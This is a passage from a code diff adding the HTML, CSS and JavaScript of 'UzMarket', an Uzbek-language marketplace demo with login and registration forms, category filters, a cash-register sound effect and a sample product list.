+      ::-webkit-scrollbar-track {
+        background: var(--bg);
+      }
+      ::-webkit-scrollbar-thumb {
+        background: var(--border);
+        border-radius: 3px;
+      }
+      .i-df {
+        display: flex;
+        gap: 80px;
+      }
+      .gemin {
+        width: 50px;
+        height: 50px;
+        border-radius: 14px;
+      }
+      .gemini {
+        width: 70px;
+        height: 70px;
+      }
+      @keyframes fadeInUp {
+        from {
+          opacity: 0;
+          transform: translateY(28px);
+        }
+        to {
+          opacity: 1;
+          transform: translateY(0);
+        }
+      }
+      @keyframes pulse {
+        0%,
+        100% {
+          box-shadow: 0 0 22px rgba(0, 132, 255, 0.3);
+        }
+        50% {
+          box-shadow: 0 0 44px rgba(0, 212, 255, 0.55);
+        }
+      }
+      @keyframes float {
+        0%,
+        100% {
+          transform: translateY(0);
+        }
+        50% {
+          transform: translateY(-9px);
+        }
+      }
+      .fade-in-up {
+        animation: fadeInUp 0.6s ease both;
+      }
+      .d1 {
+        animation-delay: 0.1s;
+      }
+      .d2 {
+        animation-delay: 0.2s;
+      }
+      .d3 {
+        animation-delay: 0.3s;
+      }
+      @media (max-width: 900px) {
+        .header-nav {
+          display: none;
+        }
+      }
+      @media (max-width: 768px) {
+        .form-row {
+          grid-template-columns: 1fr;
+        }
+        .promo-emoji {
+          display: none;
+        }
+        .promo-banner {
+          padding: 24px 18px;
+        }
+        .hero {
+          padding: 28px 0 20px;
+        }
+        .settings-grid {
+          grid-template-columns: 1fr;
+        }
+        .filter-bar {
+          gap: 8px;
+        }
+        .auth-card {
+          padding: 28px 18px;
+        }
+        .products {
+          grid-template-columns: repeat(auto-fill, minmax(160px, 1fr));
+          gap: 12px;
+        }
+        .prod-img {
+          height: 140px;
+        }
+        .toast {
+          left: 12px;
+          right: 12px;
+          bottom: 16px;
+          max-width: none;
+        }
+        #header {
+          padding: 0 14px;
+        }
+        .header-right {
+          gap: 7px;
+        }
+        .main-content {
+          padding: 0 12px;
+        }
+        .theme-wrap span.theme-lbl {
+          display: none;
+        }
+        .elon-icon-btn span.elon-lbl {
+          display: none;
+        }
+      }
+      @media (max-width: 480px) {
+        .products {
+          grid-template-columns: 1fr 1fr;
+        }
+        .categories {
+          grid-template-columns: repeat(auto-fill, minmax(88px, 1fr));
+        }
+        .hero h1 {
+          font-size: 22px;
+        }
+        .filter-sep {
+          display: none;
+        }
+        .filter-bar {
+          flex-direction: column;
+          align-items: flex-start;
+          gap: 10px;
+        }
+      }
+    </style>
+  </head>
+  <body>
+    <canvas id="bg-canvas"></canvas>
+    <div id="cursor-glow"></div>
+    <div class="toast hidden" id="toast"><span id="toast-msg">Xabar</span></div>
+    <div class="modal-backdrop" id="modal-backdrop">
+      <div class="modal">
+        <div class="modal-head">
+          <h3 id="modal-title">Modal</h3>
+          <button class="modal-close" onclick="closeModal()">×</button>
+        </div>
+        <div class="modal-body" id="modal-body"></div>
+      </div>
+    </div>
+
+    <!-- REGISTER -->
+    <div class="page" id="page-register">
+      <div class="auth-card fade-in-up">
+        <div class="i-df">
+          <div class="auth-logo">
+            <div class="logo-icon">
+              <svg
+                class="gemini"
+                viewBox="0 0 70 70"
+                fill="none"
+                xmlns="http://www.w3.org/2000/svg"
+              >
+                <rect width="70" height="70" rx="18" fill="url(#g1)" />
+                <text
+                  x="35"
+                  y="48"
+                  font-size="34"
+                  text-anchor="middle"
+                  fill="white"
+                >
+                  LOGO
+                </text>
+                <defs>
+                  <linearGradient
+                    id="g1"
+                    x1="0"
+                    y1="0"
+                    x2="70"
+                    y2="70"
+                    gradientUnits="userSpaceOnUse"
+                  >
+                    <stop stop-color="#0a84ff" />
+                    <stop offset="1" stop-color="#00d4ff" />
+                  </linearGradient>
+                </defs>
+              </svg>
+            </div>
+            <h1>UzMarket</h1>
+          </div>
+          <div class="avatar-upload-area">
+            <div
+              class="avatar-preview"
+              onclick="document.getElementById('avatar-input').click()"
+            >
+              <img id="reg-avatar-img" src="" alt="" />
+              <span id="reg-avatar-icon">USER</span>
+            </div>
+            <input
+              type="file"
+              class="avatar-change-input"
+              id="avatar-input"
+              accept="image/*"
+            />
+            <span class="avatar-upload-hint">Rasm yuklash (ixtiyoriy)</span>
+          </div>
+        </div>
+        <div class="form-row">
+          <div class="form-group">
+            <label>Ism</label
+            ><input type="text" id="reg-name" placeholder="Ismingiz" />
+          </div>
+          <div class="form-group">
+            <label>Familiya</label
+            ><input type="text" id="reg-surname" placeholder="Familiyangiz" />
+          </div>
+        </div>
+        <div class="form-group">
+          <label>Email</label
+          ><input type="email" id="reg-email" placeholder="email@gmail.com" />
+        </div>
+        <div class="form-group">
+          <label>Telefon</label
+          ><input type="tel" id="reg-phone" placeholder="+998 90 123 45 67" />
+        </div>
+        <div class="form-group">
+          <label>Parol</label
+          ><input type="password" id="reg-pass" placeholder="Kamida 6 belgi" />
+        </div>
+        <button class="btn-primary" onclick="doRegister()">
+          Ro'yxatdan o'tish
+        </button>
+        <div class="divider">yoki</div>
+        <button class="btn-google" onclick="doGoogleAuth()">
+          Google orqali kirish
+        </button>
+        <div class="auth-switch">
+          Akkauntingiz bormi? <a onclick="showPage('page-login')">Kirish</a>
+        </div>
+      </div>
+    </div>
+
+    <!-- LOGIN -->
+    <div class="page hidden" id="page-login">
+      <div class="auth-card fade-in-up">
+        <div class="auth-logo">
+          <div class="logo-icon">
+            <svg
+              class="gemini"
+              viewBox="0 0 70 70"
+              fill="none"
+              xmlns="http://www.w3.org/2000/svg"
+            >
+              <rect width="70" height="70" rx="18" fill="url(#g2)" />
+              <text
+                x="35"
+                y="48"
+                font-size="34"
+                text-anchor="middle"
+                fill="white"
+              >
+                LOGO
+              </text>
+              <defs>
+                <linearGradient
+                  id="g2"
+                  x1="0"
+                  y1="0"
+                  x2="70"
+                  y2="70"
+                  gradientUnits="userSpaceOnUse"
+                >
+                  <stop stop-color="#0a84ff" />
+                  <stop offset="1" stop-color="#00d4ff" />
+                </linearGradient>
+              </defs>
+            </svg>
+          </div>
+          <h1>Xush kelibsiz!</h1>
+          <p>UzMarket hisobingizga kiring</p>
+        </div>
+        <div class="form-group">
+          <label>Email</label
+          ><input type="email" id="login-email" placeholder="email@gmail.com" />
+        </div>
+        <div class="form-group">
+          <label>Parol</label
+          ><input type="password" id="login-pass" placeholder="Parolingiz" />
+        </div>
+        <button class="btn-primary" onclick="doLogin()">Kirish</button>
+        <div class="divider">yoki</div>
+        <button class="btn-google" onclick="doGoogleAuth()">
+          Google orqali kirish
+        </button>
+        <div class="auth-switch">
+          Akkount yo'qmi?
+          <a onclick="showPage('page-register')">Ro'yxatdan o'ting</a>
+        </div>
+      </div>
+    </div>
+
+    <!-- MAIN -->
+    <div
+      class="page hidden"
+      id="page-main"
+      style="
+        position: relative;
+        align-items: stretch;
+        justify-content: flex-start;
+      "
+    >
+      <div id="header">
+        <a class="header-logo" onclick="scrollToTop()">
+          <img
+            class="logo-img"
+            width="40"
+            height="40"
+            src="./photo_2026-06-28 16.12.31.jpeg"
+            alt="logo"
+          />
+
+          <span>UzMarket</span>
+        </a>
+        <nav class="header-nav">
+          <button class="nav-btn active" onclick="setNav(this, 'all')">
+            Barchasi
+          </button>
+          <button class="nav-btn" onclick="setNav(this, 'electronics')">
+            Elektronika
+          </button>
+          <button class="nav-btn" onclick="setNav(this, 'fashion')">
+            Kiyim
+          </button>
+          <button class="nav-btn" onclick="setNav(this, 'home')">
+            Uy-ro'zg'or
+          </button>
+          <button class="nav-btn" onclick="setNav(this, 'food')">
+            Oziq-ovqat
+          </button>
+        </nav>
+        <div class="header-right">
+          <div class="theme-wrap">
+            <span class="theme-lbl" id="t-moon">Moon</span>
+            <button
+              class="theme-toggle"
+              onclick="toggleTheme()"
+              id="theme-btn"
+            ></button>
+            <span class="theme-lbl" id="t-sun">Sun</span>
+          </div>
+          <div class="elon-icon-btn" onclick="openElonModal()">
+            <svg
+              viewBox="0 0 24 24"
+              fill="none"
+              stroke="currentColor"
+              stroke-width="1.8"
+              stroke-linecap="round"
+              stroke-linejoin="round"
+            >
+              <path d="M5 7h14"></path>
+              <path d="M7 7v10a2 2 0 0 0 2 2h6a2 2 0 0 0 2-2V7"></path>
+              <path d="M9 7V5a1 1 0 0 1 1-1h4a1 1 0 0 1 1 1v2"></path>
+              <path d="M10 11h4"></path>
+            </svg>
+            <span class="elon-lbl">E'lon</span>
+          </div>
+          <div class="icon-btn" onclick="openFavorites()">
+            <svg
+              viewBox="0 0 24 24"
+              fill="none"
+              stroke="currentColor"
+              stroke-width="1.8"
+              stroke-linecap="round"
+              stroke-linejoin="round"
+            >
+              <path
+                d="M12 20s-6-3.7-6-9a4 4 0 0 1 7-2.3A4 4 0 0 1 20 11c0 5.3-6 9-8 9Z"
+              ></path>
+            </svg>
+            <span class="badge" id="fav-count-badge">0</span>
+          </div>
+          <div class="icon-btn" onclick="openCart()">
+            <svg
+              viewBox="0 0 24 24"
+              fill="none"
+              stroke="currentColor"
+              stroke-width="1.8"
+              stroke-linecap="round"
+              stroke-linejoin="round"
+            >
+              <circle cx="9" cy="20" r="1.5"></circle>
+              <circle cx="18" cy="20" r="1.5"></circle>
+              <path
+                d="M3 4h2l2.2 10.2a1 1 0 0 0 1 .8h8.4a1 1 0 0 0 1-.8L17 8H7"
+              ></path>
+            </svg>
+            <span class="badge" id="cart-count">0</span>
+          </div>
+          <div style="position: relative">
+            <div
+              class="user-avatar-btn"
+              id="user-avatar-btn"
+              onclick="toggleDropdown()"
+            >
+              <img id="header-avatar-img" src="" alt="" />
+              <span id="header-avatar-initials">U</span>
+            </div>
+            <div class="user-dropdown closed" id="user-dropdown">
+              <div class="dropdown-header">
+                <div class="dropdown-avatar">
+                  <img id="dd-avatar-img" src="" alt="" /><span
+                    id="dd-avatar-initials"
+                    >U</span
+                  >
+                </div>
+                <div class="dropdown-info">
+                  <h3 id="dd-name">Foydalanuvchi</h3>
+                  <p id="dd-email">email@gmail.com</p>
+                </div>
+              </div>
+              <div class="dropdown-stats">
+                <div class="stat-item">
+                  <div class="num" id="dd-orders">0</div>
+                  <div class="lbl">Buyurtmalar</div>
+                </div>
+                <div class="stat-item">
+                  <div class="num" id="dd-favs">0</div>
+                  <div class="lbl">Sevimlilar</div>
+                </div>
+              </div>
+              <div class="dropdown-menu">
+                <div
+                  class="dropdown-item"
+                  onclick="
+                    document.getElementById('profile-avatar-input').click()
+                  "
+                >
+                  <span class="di-icon">
+                    <svg
+                      viewBox="0 0 24 24"
+                      fill="none"
+                      stroke="currentColor"
+                      stroke-width="1.8"
+                      stroke-linecap="round"
+                      stroke-linejoin="round"
+                    >
+                      <rect x="4" y="5" width="16" height="14" rx="2"></rect>
+                      <path d="M8 13l2.5-2.5 2.2 2.2 3.3-4.2 2 2.5"></path>
+                    </svg>
+                  </span>
+                  Rasm o'zgartirish
+                  <input
+                    type="file"
+                    id="profile-avatar-input"
+                    class="avatar-change-input"
+                    accept="image/*"
+                  />
+                </div>
+                <div class="dropdown-item" onclick="openElonModal()">
+                  <span class="di-icon">
+                    <svg
+                      viewBox="0 0 24 24"
+                      fill="none"
+                      stroke="currentColor"
+                      stroke-width="1.8"
+                      stroke-linecap="round"
+                      stroke-linejoin="round"
+                    >
+                      <path d="M5 7h14"></path>
+                      <path d="M7 7v10a2 2 0 0 0 2 2h6a2 2 0 0 0 2-2V7"></path>
+                      <path d="M9 7V5a1 1 0 0 1 1-1h4a1 1 0 0 1 1 1v2"></path>
+                    </svg>
+                  </span>
+                  E'lon berish
+                </div>
+                <div class="dropdown-item" onclick="openMyElons()">
+                  <span class="di-icon">
+                    <svg
+                      viewBox="0 0 24 24"
+                      fill="none"
+                      stroke="currentColor"
+                      stroke-width="1.8"
+                      stroke-linecap="round"
+                      stroke-linejoin="round"
+                    >
+                      <rect x="4" y="4" width="16" height="16" rx="2"></rect>
+                      <path d="M8 8h8"></path>
+                      <path d="M8 12h8"></path>
+                      <path d="M8 16h5"></path>
+                    </svg>
+                  </span>
+                  Mening e'lonlarim
+                </div>
+                <div class="dropdown-item" onclick="openOrders()">
+                  <span class="di-icon">
+                    <svg
+                      viewBox="0 0 24 24"
+                      fill="none"
+                      stroke="currentColor"
+                      stroke-width="1.8"
+                      stroke-linecap="round"
+                      stroke-linejoin="round"
+                    >
+                      <path d="M7 7h10"></path>
+                      <path d="M7 12h10"></path>
+                      <path d="M7 17h6"></path>
+                      <rect x="4" y="4" width="16" height="16" rx="2"></rect>
+                    </svg>
+                  </span>
+                  Buyurtmalarim
+                </div>
+                <div class="dropdown-item" onclick="openFavorites()">
+                  <span class="di-icon">
+                    <svg
+                      viewBox="0 0 24 24"
+                      fill="none"
+                      stroke="currentColor"
+                      stroke-width="1.8"
+                      stroke-linecap="round"
+                      stroke-linejoin="round"
+                    >
+                      <path
+                        d="M12 20s-6-3.7-6-9a4 4 0 0 1 7-2.3A4 4 0 0 1 20 11c0 5.3-6 9-8 9Z"
+                      ></path>
+                    </svg>
+                  </span>
+                  Sevimlilar
+                </div>
+                <div class="dropdown-item" onclick="openSettings()">
+                  <span class="di-icon">
+                    <svg
+                      viewBox="0 0 24 24"
+                      fill="none"
+                      stroke="currentColor"
+                      stroke-width="1.8"
+                      stroke-linecap="round"
+                      stroke-linejoin="round"
+                    >
+                      <circle cx="12" cy="12" r="3"></circle>
+                      <path
+                        d="M19 12a7 7 0 0 0-.1-1l2-1.5-2-3.4-2.4 1a7 7 0 0 0-1.7-1L14 2h-4l-.8 2.1a7 7 0 0 0-1.7 1l-2.4-1-2 3.4 2 1.5A7 7 0 0 0 5 12a7 7 0 0 0 .1 1l-2 1.5 2 3.4 2.4-1a7 7 0 0 0 1.7 1L10 22h4l.8-2.1a7 7 0 0 0 1.7-1l2.4 1 2-3.4-2-1.5c.1-.3.1-.7.1-1Z"
+                      ></path>
+                    </svg>
+                  </span>
+                  Sozlamalar
+                </div>
+                <div class="dropdown-item danger" onclick="doLogout()">
+                  <span class="di-icon">
+                    <svg
+                      viewBox="0 0 24 24"
+                      fill="none"
+                      stroke="currentColor"
+                      stroke-width="1.8"
+                      stroke-linecap="round"
+                      stroke-linejoin="round"
+                    >
+                      <path
+                        d="M9 6V4a2 2 0 0 1 2-2h6a2 2 0 0 1 2 2v16a2 2 0 0 1-2 2h-6a2 2 0 0 1-2-2v-2"
+                      ></path>
+                      <path d="M13 12H3"></path>
+                      <path d="m7 8-4 4 4 4"></path>
+                    </svg>
+                  </span>
+                  Chiqish
+                </div>
+              </div>
+            </div>
+          </div>
+        </div>
+      </div>
+
+      <div id="main-page">
+        <div class="main-content">
+          <div class="hero fade-in-up">
+            <h1>O'zbekistonning eng yirik<br /><span>onlayn bozori</span></h1>
+            <p>
+              Millionlab mahsulotlar — tez yetkazib berish bilan. Bugun buyurtma
+              bering!
+            </p>
+            <div class="hero-search">
+              <input
+                type="text"
+                placeholder="Mahsulot qidirish..."
+                id="search-input"
+                oninput="filterProducts()"
+              />
+              <button onclick="filterProducts()">Qidirish</button>
+            </div>
+            <div class="hero-tags">
+              <span class="hero-tag" onclick="searchTag(this)">iPhone</span>
+              <span class="hero-tag" onclick="searchTag(this)">Nike</span>
+              <span class="hero-tag" onclick="searchTag(this)">Noutbuk</span>
+              <span class="hero-tag" onclick="searchTag(this)"
+                >PlayStation</span
+              >
+              <span class="hero-tag" onclick="searchTag(this)">Ko'ylak</span>
+              <span class="hero-tag" onclick="searchTag(this)"
+                >Uy jihozlari</span
+              >
+            </div>
+          </div>
+
+          <div class="section fade-in-up d1">
+            <div class="section-head">
+              <h2>Kategoriyalar</h2>
+              <a onclick="resetFilters()">Barchasi</a>
+            </div>
+            <div class="categories">
+              <div class="cat-card" onclick="filterCat('Elektronika')">
+                <span class="cat-icon">
+                  <svg
+                    viewBox="0 0 24 24"
+                    fill="none"
+                    stroke="currentColor"
+                    stroke-width="1.8"
+                    stroke-linecap="round"
+                    stroke-linejoin="round"
+                  >
+                    <rect x="3" y="5" width="18" height="12" rx="2"></rect>
+                    <path d="M8 19h8"></path>
+                    <path d="M10 10h4"></path>
+                  </svg>
+                </span>
+                <div class="cat-name">Elektronika</div>
+                <div class="cat-count">2 480 ta</div>
+              </div>
+              <div class="cat-card" onclick="filterCat('Kiyim')">
+                <span class="cat-icon">
+                  <svg
+                    viewBox="0 0 24 24"
+                    fill="none"
+                    stroke="currentColor"
+                    stroke-width="1.8"
+                    stroke-linecap="round"
+                    stroke-linejoin="round"
+                  >
+                    <path d="M8 4h8l2 3-2 2-2-1-2 1-2-1-2 1-2-2 2-3Z"></path>
+                    <path d="M7 9v11h10V9"></path>
+                  </svg>
+                </span>
+                <div class="cat-name">Kiyim</div>
+                <div class="cat-count">5 120 ta</div>
+              </div>
+              <div class="cat-card" onclick="filterCat('Uy')">
+                <span class="cat-icon">
+                  <svg
+                    viewBox="0 0 24 24"
+                    fill="none"
+                    stroke="currentColor"
+                    stroke-width="1.8"
+                    stroke-linecap="round"
+                    stroke-linejoin="round"
+                  >
+                    <path d="M3 10.5 12 4l9 6.5"></path>
+                    <path d="M5 9.5v10h14v-10"></path>
+                    <path d="M9 19.5v-5h6v5"></path>
+                  </svg>
+                </span>
+                <div class="cat-name">Uy-ro'zg'or</div>
+                <div class="cat-count">3 890 ta</div>
+              </div>
+              <div class="cat-card" onclick="filterCat('Oziq')">
+                <span class="cat-icon">
+                  <svg
+                    viewBox="0 0 24 24"
+                    fill="none"
+                    stroke="currentColor"
+                    stroke-width="1.8"
+                    stroke-linecap="round"
+                    stroke-linejoin="round"
+                  >
+                    <path d="M5 5h10a2 2 0 0 1 2 2v7a2 2 0 0 1-2 2H8"></path>
+                    <path d="M5 5v12a2 2 0 0 0 2 2h2"></path>
+                    <path d="M15 9h2a2 2 0 0 1 2 2v2"></path>
+                  </svg>
+                </span>
+                <div class="cat-name">Oziq-ovqat</div>
+                <div class="cat-count">1 670 ta</div>
+              </div>
+              <div class="cat-card" onclick="filterCat('Sport')">
+                <span class="cat-icon">
+                  <svg
+                    viewBox="0 0 24 24"
+                    fill="none"
+                    stroke="currentColor"
+                    stroke-width="1.8"
+                    stroke-linecap="round"
+                    stroke-linejoin="round"
+                  >
+                    <path d="M6 8h2"></path>
+                    <path d="M16 8h2"></path>
+                    <path d="M8 8v8"></path>
+                    <path d="M16 8v8"></path>
+                    <path d="M10 12h4"></path>
+                    <path d="M6 16h12"></path>
+                  </svg>
+                </span>
+                <div class="cat-name">Sport</div>
+                <div class="cat-count">920 ta</div>
+              </div>
+              <div class="cat-card" onclick="filterCat('Avtomobil')">
+                <span class="cat-icon">
+                  <svg
+                    viewBox="0 0 24 24"
+                    fill="none"
+                    stroke="currentColor"
+                    stroke-width="1.8"
+                    stroke-linecap="round"
+                    stroke-linejoin="round"
+                  >
+                    <rect x="3" y="8" width="18" height="8" rx="2"></rect>
+                    <circle cx="8" cy="16" r="1.5"></circle>
+                    <circle cx="16" cy="16" r="1.5"></circle>
+                    <path d="M7 8V6"></path>
+                    <path d="M17 8V6"></path>
+                  </svg>
+                </span>
+                <div class="cat-name">Avtomobil</div>
+                <div class="cat-count">750 ta</div>
+              </div>
+              <div class="cat-card" onclick="filterCat('Kitob')">
+                <span class="cat-icon">
+                  <svg
+                    viewBox="0 0 24 24"
+                    fill="none"
+                    stroke="currentColor"
+                    stroke-width="1.8"
+                    stroke-linecap="round"
+                    stroke-linejoin="round"
+                  >
+                    <path d="M5 5h8a2 2 0 0 1 2 2v10a2 2 0 0 0-2-2H5"></path>
+                    <path d="M19 5H11a2 2 0 0 0-2 2v10a2 2 0 0 1 2-2h8"></path>
+                  </svg>
+                </span>
+                <div class="cat-name">Kitoblar</div>
+                <div class="cat-count">4 300 ta</div>
+              </div>
+              <div class="cat-card" onclick="filterCat('Oyinchoq')">
+                <span class="cat-icon">
+                  <svg
+                    viewBox="0 0 24 24"
+                    fill="none"
+                    stroke="currentColor"
+                    stroke-width="1.8"
+                    stroke-linecap="round"
+                    stroke-linejoin="round"
+                  >
+                    <circle cx="12" cy="12" r="7"></circle>
+                    <path d="M12 5v2"></path>
+                    <path d="M12 17v2"></path>
+                    <path d="M5 12h2"></path>
+                    <path d="M17 12h2"></path>
+                  </svg>
+                </span>
+                <div class="cat-name">O'yinchoqlar</div>
+                <div class="cat-count">1 250 ta</div>
+              </div>
+            </div>
+          </div>
+
+          <div class="promo-banner fade-in-up d2">
+            <div class="promo-text">
+              <h2>Yozgi chegirmalar<br />-30% gacha</h2>
+              <p>Faqat shu hafta. Minglab mahsulotlarda katta chegirmalar.</p>
+              <button class="btn-outline" onclick="filterCat('all')">
+                Chegirmalarni ko'rish
+              </button>
+            </div>
+            <div class="promo-emoji">
+              <svg
+                viewBox="0 0 24 24"
+                fill="none"
+                stroke="currentColor"
+                stroke-width="1.8"
+                stroke-linecap="round"
+                stroke-linejoin="round"
+              >
+                <path d="M5 7h14"></path>
+                <path d="M7 7v10a2 2 0 0 0 2 2h6a2 2 0 0 0 2-2V7"></path>
+                <path d="M9 11h6"></path>
+                <path d="M9 15h4"></path>
+              </svg>
+            </div>
+          </div>
+
+          <div class="section fade-in-up d3">
+            <div class="section-head">
+              <h2 id="products-title">Ommabop mahsulotlar</h2>
+              <a onclick="openCart()">Savatim</a>
+            </div>
+            <div class="filter-bar">
+              <div class="filter-group">
+                <span class="filter-label">Holat:</span>
+                <button
+                  class="filter-chip active"
+                  data-cond="all"
+                  onclick="setCondFilter(this, 'all')"
+                >
+                  Barchasi
+                </button>
+                <button
+                  class="filter-chip"
+                  data-cond="Yangi"
+                  onclick="setCondFilter(this, 'Yangi')"
+                >
+                  Yangi
+                </button>
+                <button
+                  class="filter-chip"
+                  data-cond="Ishlatilgan"
+                  onclick="setCondFilter(this, 'Ishlatilgan')"
+                >
+                  Ishlatilgan
+                </button>
+              </div>
+              <div class="filter-sep"></div>
+              <div class="filter-group">
+                <span class="filter-label">Reyting:</span>
+                <button
+                  class="filter-chip active"
+                  data-rating="0"
+                  onclick="setRatingFilter(this, 0)"
+                >
+                  Barchasi
+                </button>
+                <button
+                  class="filter-chip"
+                  data-rating="4"
+                  onclick="setRatingFilter(this, 4)"
+                >
+                  4+
+                </button>
+                <button
+                  class="filter-chip"
+                  data-rating="4.5"
+                  onclick="setRatingFilter(this, 4.5)"
+                >
+                  4.5+
+                </button>
+                <button
+                  class="filter-chip"
+                  data-rating="5"
+                  onclick="setRatingFilter(this, 5)"
+                >
+                  5.0
+                </button>
+              </div>
+              <div class="filter-sep"></div>
+              <div class="filter-group">
+                <span class="filter-label">Saralash:</span>
+                <select
+                  class="sort-select"
+                  onchange="setSortFilter(this.value)"
+                >
+                  <option value="default">Standart</option>
+                  <option value="price-asc">Narx ASC</option>
+                  <option value="price-desc">Narx DESC</option>
+                  <option value="rating">Reyting</option>
+                  <option value="reviews">Sharhlar</option>
+                </select>
+              </div>
+            </div>
+            <div class="products" id="products-grid"></div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <script>
+      // ========== CASH REGISTER SOUND ==========
+      function playCashRegister() {
+        try {
+          const AudioCtx = window.AudioContext || window.webkitAudioContext;
+          if (!AudioCtx) return;
+          const ctx = new AudioCtx();
+          const t = ctx.currentTime;
+
+          // "ding" bell sound
+          const osc1 = ctx.createOscillator();
+          const gain1 = ctx.createGain();
+          osc1.connect(gain1);
+          gain1.connect(ctx.destination);
+          osc1.type = "sine";
+          osc1.frequency.setValueAtTime(1318, t);
+          osc1.frequency.exponentialRampToValueAtTime(880, t + 0.15);
+          gain1.gain.setValueAtTime(0.4, t);
+          gain1.gain.exponentialRampToValueAtTime(0.001, t + 0.5);
+          osc1.start(t);
+          osc1.stop(t + 0.5);
+
+          // "ka-ching" click
+          const bufSize = ctx.sampleRate * 0.04;
+          const buf = ctx.createBuffer(1, bufSize, ctx.sampleRate);
+          const data = buf.getChannelData(0);
+          for (let i = 0; i < bufSize; i++)
+            data[i] = (Math.random() * 2 - 1) * (1 - i / bufSize);
+          const src = ctx.createBufferSource();
+          const gain2 = ctx.createGain();
+          src.buffer = buf;
+          src.connect(gain2);
+          gain2.connect(ctx.destination);
+          gain2.gain.setValueAtTime(0.3, t + 0.02);
+          gain2.gain.exponentialRampToValueAtTime(0.001, t + 0.08);
+          src.start(t + 0.02);
+
+          // second ding
+          const osc2 = ctx.createOscillator();
+          const gain3 = ctx.createGain();
+          osc2.connect(gain3);
+          gain3.connect(ctx.destination);
+          osc2.type = "sine";
+          osc2.frequency.setValueAtTime(1760, t + 0.1);
+          osc2.frequency.exponentialRampToValueAtTime(1318, t + 0.25);
+          gain3.gain.setValueAtTime(0.25, t + 0.1);
+          gain3.gain.exponentialRampToValueAtTime(0.001, t + 0.55);
+          osc2.start(t + 0.1);
+          osc2.stop(t + 0.55);
+
+          setTimeout(() => {
+            try {
+              ctx.close();
+            } catch (e) {}
+          }, 700);
+        } catch (e) {
+          console.warn("Sound error:", e);
+        }
+      }
+
+      // ========== PRODUCTS DATA ==========
+      const PRODUCTS_BASE = [
+        {
+          id: 1,
+          name: "iPhone 15 Pro Max",
+          cat: "Elektronika",
+          price: 14200000,
+          img: "https://images.unsplash.com/photo-1695048133142-1a9c7f2b0f59?auto=format&fit=crop&w=900&q=80",
+          seller: "TechStore UZ",
+          rating: 4.9,
+          reviews: 1284,
+          badge: "Yangi",
+          condition: "Yangi",
+          isUserElon: false,
+        },
+        {
+          id: 2,
+          name: "Nike Air Max 2024",
+          cat: "Kiyim",
+          price: 980000,
+          img: "https://images.unsplash.com/photo-1542291026-7eec264c27ff?auto=format&fit=crop&w=900&q=80",
+          seller: "SportWorld",
+          rating: 4.7,
+          reviews: 567,
+          badge: null,
+          condition: "Yangi",
+          isUserElon: false,
+        },
+        {
+          id: 3,
+          name: 'Samsung 65" QLED TV',
+          cat: "Elektronika",
+          price: 8500000,
+          img: "https://images.unsplash.com/photo-1593305841991-05c297ba4575?auto=format&fit=crop&w=900&q=80",
+          seller: "ElectroUZ",
+          rating: 4.8,
+          reviews: 342,
+          badge: "TOP",
+          condition: "Yangi",
+          isUserElon: false,
+        },
+        {
+          id: 4,
+          name: "Divan to'plami (3+1+1)",
+          cat: "Uy",
+          price: 3200000,
+          img: "https://images.unsplash.com/photo-1555041469-a586c61ea9bc?auto=format&fit=crop&w=900&q=80",
+          seller: "MebelShop",
+          rating: 4.6,
+          reviews: 189,
+          badge: null,
+          condition: "Ishlatilgan",
+          isUserElon: false,
+        },
+        {
+          id: 5,
+          name: "MacBook Air M3",
+          cat: "Elektronika",
+          price: 18900000,
+          img: "https://images.unsplash.com/photo-1517336714731-489689fd1ca8?auto=format&fit=crop&w=900&q=80",
+          seller: "AppleUZ",
+          rating: 5.0,
+          reviews: 892,
+          badge: "PRO",
+          condition: "Yangi",
+          isUserElon: false,
+        },
+        {
+          id: 6,
+          name: "Adidas Yeezy Boost",
+          cat: "Kiyim",
+          price: 1450000,
+          img: "https://images.unsplash.com/photo-1600185365483-26d7a4cc7519?auto=format&fit=crop&w=900&q=80",
+          seller: "FashionBuy",
+          rating: 4.5,
+          reviews: 231,
+          badge: null,
+          condition: "Yangi",
+          isUserElon: false,
+        },
+        {
+          id: 7,
+          name: "PlayStation 5 Bundle",
+          cat: "Elektronika",
+          price: 6800000,
+          img: "https://images.unsplash.com/photo-1606813907291-d86efa9b94db?auto=format&fit=crop&w=900&q=80",
+          seller: "GameZone",
+          rating: 4.9,
+          reviews: 445,
+          badge: "HIT",
+          condition: "Yangi",
+          isUserElon: false,
+        },
+        {
+          id: 8,
+          name: "Qovun to'plami 5kg",
+          cat: "Oziq",
+          price: 45000,
+          img: "https://images.unsplash.com/photo-1610832958506-aa56368176cf?auto=format&fit=crop&w=900&q=80",
+          seller: "FermerBazor",
+          rating: 4.4,
+          reviews: 98,
+          badge: null,
+          condition: "Yangi",
+          isUserElon: false,
+        },
+        {
+          id: 9,
+          name: "Velosiped Trek 2024",
+          cat: "Sport",
+          price: 2100000,
+          img: "https://images.unsplash.com/photo-1524592094714-0f0654e20314?auto=format&fit=crop&w=900&q=80",
+          seller: "SportElite",
+          rating: 4.7,
+          reviews: 167,
+          badge: null,
+          condition: "Ishlatilgan",
+          isUserElon: false,
+        },
+        {
+          id: 10,
+          name: "Poyabzal to'plami ayollar",
+          cat: "Kiyim",
+          price: 380000,
+          img: "https://images.unsplash.com/photo-1543163521-1bf539c55dd2?auto=format&fit=crop&w=900&q=80",
+          seller: "ModaBazor",
+          rating: 4.3,
+          reviews: 415,
+          badge: "Sale",
+          condition: "Yangi",
+          isUserElon: false,
+        },
+        {
+          id: 11,
+          name: "Robot changso'rg'ich",
+          cat: "Uy",
+          price: 1890000,
+          img: "https://images.unsplash.com/photo-1581579185169-95b3c0f85c25?auto=format&fit=crop&w=900&q=80",
+          seller: "SmartHome",
+          rating: 4.6,
+          reviews: 328,
+          badge: null,
+          condition: "Yangi",
+          isUserElon: false,
+        },
+        {
+          id: 12,
+          name: "AirPods Pro 2",
+          cat: "Elektronika",
+          price: 2300000,
+          img: "https://images.unsplash.com/photo-1588423771075-7937b6f9a6f8?auto=format&fit=crop&w=900&q=80",
+          seller: "TechStore UZ",
+          rating: 4.8,
+          reviews: 721,
+          badge: "Yangi",
+          condition: "Yangi",
+          isUserElon: false,
+        },
+        {
+          id: 13,
+          name: "Dell XPS 13",
+          cat: "Elektronika",
+          price: 13500000,
+          img: "https://images.unsplash.com/photo-1496181133206-80ce9b88a853?auto=format&fit=crop&w=900&q=80",
+          seller: "TechStore UZ",
+          rating: 4.8,
+          reviews: 188,
+          badge: "New",
+          condition: "Yangi",
+          isUserElon: false,
+        },
+        {
+          id: 14,
+          name: "Sony WH-1000XM5",
+          cat: "Elektronika",
+          price: 4100000,
